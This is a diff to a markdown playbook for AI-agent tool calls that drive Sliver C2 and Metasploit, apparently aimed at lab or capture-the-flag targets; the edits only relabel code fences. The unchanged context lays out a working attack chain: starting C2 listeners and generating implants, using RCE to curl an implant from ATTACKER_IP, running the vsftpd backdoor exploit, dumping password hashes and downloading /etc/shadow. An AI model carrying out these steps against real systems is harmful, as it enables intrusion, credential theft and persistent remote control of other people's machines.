@@ -80,7 +80,7 @@ Do you have RCE (can run commands on target)?
 
 ### Step 1: Start Sliver listener
 
-```
+```text
 sliver_listener_mtls(host="0.0.0.0", port=4443)
 # Or HTTP if mTLS is blocked:
 sliver_listener_http(domain="", host="0.0.0.0", port=8080)
@@ -88,7 +88,7 @@ sliver_listener_http(domain="", host="0.0.0.0", port=8080)
 
 ### Step 2: Generate implant
 
-```
+```text
 sliver_implant_generate(
   name="op-implant",
   os="linux",                    # or "windows", "darwin"
@@ -115,7 +115,7 @@ curl -sk https://target/api/endpoint -d '{"cmd":"curl http://ATTACKER_IP:8888/IM
 
 ### Step 4: Wait for callback and interact
 
-```
+```text
 sliver_beacons    → find the beacon UUID
 sliver_exec(target_type="beacon", target_id="<uuid>", exe="/usr/bin/whoami")
 sliver_cat(target_type="beacon", target_id="<uuid>", path="/home/user/user.txt")
@@ -137,14 +137,14 @@ sliver_cat(target_type="beacon", target_id="<uuid>", path="/home/user/user.txt")
 
 ### Pre-flight checks
 
-```
+```text
 msf_status        → version, module counts, sessions, jobs
 msf_version       → just the version info
 ```
 
 ### Reconnaissance
 
-```
+```text
 msf_search_exploits(search="smb")       → find exploit modules
 msf_search_auxiliary(search="scanner")  → find scanner modules
 msf_search_payloads(search="meterpreter/reverse_tcp") → find payloads
@@ -187,7 +187,7 @@ msf_job_stop(job_id=0)
 
 ### Run an exploit module directly
 
-```
+```text
 msf_run_exploit(
   module_name="unix/ftp/vsftpd_234_backdoor",
   options={ RHOSTS: "10.10.10.5" },
@@ -197,14 +197,14 @@ msf_run_exploit(
 
 ### Console access
 
-```
+```text
 msf_console(command="db_nmap -sV 10.10.10.5", timeout=60)
 msf_console(command="setg LHOST 10.10.14.175")
 ```
 
 ### Post-exploitation (meterpreter only)
 
-```
+```text
 msf_run_post(module_name="linux/gather/hashdump", session_id=1)
 msf_session_command(session_id=1, command="sysinfo")
 msf_session_command(session_id=1, command="getuid")
@@ -226,7 +226,7 @@ msf_session_command(session_id=1, command="getuid")
 
 ### Pre-flight checks
 
-```
+```text
 sliver_status     → server version, session/beacon/job counts, operator info
 sliver_version    → just the version
 sliver_sessions   → list interactive sessions
@@ -247,7 +247,7 @@ Both use the same tools — just change `target_type` and `target_id`:
 
 ### File operations
 
-```
+```text
 sliver_cat(target, path="/etc/hostname")            → read small text files inline
 sliver_download(target, remote_path="/etc/shadow")   → download to pi-sliver dir
 sliver_upload(target, local_path="/tmp/tool", remote_path="/tmp/tool")
@@ -260,7 +260,7 @@ sliver_rm(target, path="/tmp/implant")
 
 ### Reconnaissance on implant
 
-```
+```text
 sliver_ps(target)                → process list
 sliver_ifconfig(target)          → network interfaces
 sliver_netstat(target)           → active connections (may timeout on beacons)
@@ -269,14 +269,14 @@ sliver_screenshot(target)        → capture screen (needs GUI on target)
 
 ### Process control
 
-```
+```text
 sliver_exec(target, exe="/usr/bin/kill", args=["-9", "1234"])
 sliver_terminate(target, pid=1234)
 ```
 
 ### Implant management
 
-```
+```text
 sliver_implants                  → list all built implants
 sliver_implant_regenerate(name="FRIENDLY_TENEMENT")  → re-download a build
 sliver_implant_delete(name="old-implant")             → remove from server cache
@@ -284,7 +284,7 @@ sliver_implant_delete(name="old-implant")             → remove from server cac
 
 ### Listener management
 
-```
+```text
 sliver_listener_mtls(host="0.0.0.0", port=4443)
 sliver_listener_http(domain="c2.example.com", host="0.0.0.0", port=8080)
 sliver_listener_https(domain="c2.example.com", host="0.0.0.0", port=443, acme=true)
@@ -308,7 +308,7 @@ jitter). This means:
    - Use `sliver_exec` with bash one-liners instead of native tools for heavy
      ops:
 
-     ```
+     ```text
      sliver_exec(target, exe="/bin/bash", args=["-c", "netstat -tlnp"])
      ```
 
@@ -321,7 +321,7 @@ jitter). This means:
 
 ## Full exploitation example: RCE on a Linux target
 
-```
+```text
 # 1. Confirm RCE via bash (curl to vulnerable endpoint)
 
 # 2. Start Sliver listener
